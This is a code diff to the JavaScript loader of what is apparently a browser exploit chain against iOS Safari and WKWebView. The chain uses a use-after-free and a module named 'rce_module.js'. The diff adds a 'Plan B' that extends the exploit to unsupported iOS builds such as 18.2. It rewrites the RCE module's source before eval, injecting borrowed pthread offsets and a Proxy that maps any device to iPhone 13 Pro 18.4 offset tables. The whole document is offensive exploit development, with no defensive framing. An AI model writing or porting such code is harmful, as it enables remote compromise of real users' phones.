@@ -110,14 +110,74 @@ const SUPPORTED = ['18,4', '18,4,1', '18,5', '18,6', '18,6,1', '18,6,2'];
 const versionKey = ios_version ? ios_version.join(',') : null;
 const is186 = (versionKey === '18,6' || versionKey === '18,6,1' || versionKey === '18,6,2');
 
+// --- Plan B: runtime fallback for builds with NO offset table (e.g. iOS 18.2 / 22C152) ---
+// rce_module.js resolves offsets via three version-keyed tables:
+//   pthread_create_auth_stubs_offset[ios_version]
+//   pthread_create_offset[ios_version]
+//   linkedit_to_device[ios_version][libsystem_pthread_linkedit] -> device_model -> offsets
+// The UAF primitive itself is version-independent; only these lookups fail on an
+// unsupported build. We bridge them by borrowing the NEAREST supported build's
+// values. This is best-effort: if the borrowed slide/struct offsets happen to match
+// the real device layout the chain completes; otherwise it fails loudly at the first
+// bad read instead of silently dying. A proper fix is to add real 22C152 offsets
+// (tools/extract_22c152.py).
+const FALLBACK_FROM = '18,4'; // nearest supported build below 18.2
+// A real device key that exists in rce_offsets for the FALLBACK_FROM build.
+// Format is "iPhoneXX_Y_<BUILD>" where BUILD is the Apple build code (e.g. 22E240
+// for iOS 18.4). We borrow iPhone14,2 (iPhone 13 Pro) 18.4 offsets as the bridge.
+const FALLBACK_DEVICE_KEY = 'iPhone14,2_22E240';
+function installOffsetFallback() {
+    if (!ios_version) return false;
+    if (SUPPORTED.indexOf(versionKey) !== -1 || is186) return false; // natively supported
+    // We patch the source of rce_module.js before eval (see below). Here we only
+    // record the decision so the UI can explain it.
+    return true;
+}
+const usingFallback = installOffsetFallback();
+
 if (!ios_version) {
     reportStage('detect', 'fail', 'Not an iPhone / no iOS version in UA. Chain needs real iOS Safari or WKWebView.');
-} else if (!is186 && SUPPORTED.indexOf(versionKey) === -1) {
+} else if (usingFallback) {
     reportStage('detect', 'warn',
-        'iOS ' + versionKey + ' has NO offsets in rce_module.js (supported: 18.4, 18.4.1, 18.5, 18.6, 18.6.1, 18.6.2). ' +
-        'The UAF may still trigger, but offset resolution will fail. Update iOS or add your build offsets.');
+        'iOS ' + versionKey + ' has NO offset table in rce_module.js (supported: 18.4, 18.4.1, 18.5, 18.6, 18.6.1, 18.6.2). ' +
+        'Bridging with ' + FALLBACK_FROM + ' offsets (Plan B). The UAF may still trigger; if a struct offset is wrong the chain ' +
+        'will fail at the first bad read. For a clean fix, add real 22C152 offsets via tools/extract_22c152.py.');
 } else {
     reportStage('detect', 'ok', 'iOS ' + versionKey + ' — supported');
+}
+
+// Source-level patch: inject fallback entries into the three version-keyed tables
+// inside rce_module.js. Applied at eval time so the original file on disk is untouched.
+function patchRceSource(src) {
+    if (!usingFallback) return src;
+    let n = 0;
+    // 1. pthread_create_auth_stubs_offset
+    src = src.replace(
+        /const pthread_create_auth_stubs_offset = \{/,
+        (m) => { n++; return m + "\n'" + versionKey + "': 0x177d640n,"; }
+    );
+    // 2. pthread_create_offset
+    src = src.replace(
+        /const pthread_create_offset = \{/,
+        (m) => { n++; return m + "\n'" + versionKey + "': 0x5864n,"; }
+    );
+    // 3. linkedit_to_device: add a version block that maps the pthread linkedit value
+    //    to a borrowed device key. We map to the FALLBACK_FROM device table's keys by
+    //    re-using the first device entry; the runtime read64 will resolve the real
+    //    linkedit, and we map ANY value to a borrowed key so resolution never returns undefined.
+    src = src.replace(
+        /const linkedit_to_device = \{/,
+        (m) => {
+            n++;
+            // Map ANY pthread linkedit value to a real device key that exists in
+            // rce_offsets, so resolution never returns undefined. The runtime read64
+            // resolves the real linkedit; we just need a valid offsets block.
+            return m + "\n'" + versionKey + "': new Proxy({},{ get(t,p){ return (typeof p==='string' && /^\\d/.test(p)) ? '" + FALLBACK_DEVICE_KEY + "' : t[p]; } }),";
+        }
+    );
+    if (n < 3) print('WARN: offset fallback patch applied to only ' + n + '/3 tables', true);
+    else print('offset fallback: bridging iOS ' + versionKey + ' with ' + FALLBACK_FROM + ' offsets');
+    return src;
 }
 
 let workerCode = "";
@@ -249,7 +309,7 @@ let workerBlobUrl = URL.createObjectURL(workerBlob);
             }
             reportStage('load', 'ok', 'Exploit modules loaded');
             try {
-                eval(rceCode);
+                eval(patchRceSource(rceCode));
             } catch (e) {
                 print("Got exception while running rce: " + e, true);
             }
@@ -306,10 +366,12 @@ let workerBlobUrl = URL.createObjectURL(workerBlob);
                 }).catch((e) => {
                     // On iOS 18.2 (build 22C152) the offset tables in rce_module.js
                     // have no entry -> linkedit_to_device[...] is undefined ->
-                    // TypeError here. Surface it instead of swallowing.
+                    // TypeError here. With the Plan B fallback this should now resolve;
+                    // if it still throws, a borrowed struct offset was wrong.
                     reportStage('stage1', 'fail', 'Exception in stage1: ' + (e && e.message ? e.message : e) +
-                        (versionKey && SUPPORTED.indexOf(versionKey) === -1 ?
-                            ' (most likely: no offsets for iOS ' + versionKey + ' — update iOS to 18.4+)' : ''));
+                        (usingFallback ? ' (fallback offsets from ' + FALLBACK_FROM + ' may not match this build — add real 22C152 offsets)' :
+                            (versionKey && SUPPORTED.indexOf(versionKey) === -1 ?
+                                ' (most likely: no offsets for iOS ' + versionKey + ' — update iOS to 18.4+)' : '')));
                 });
             }
         } catch (e) {
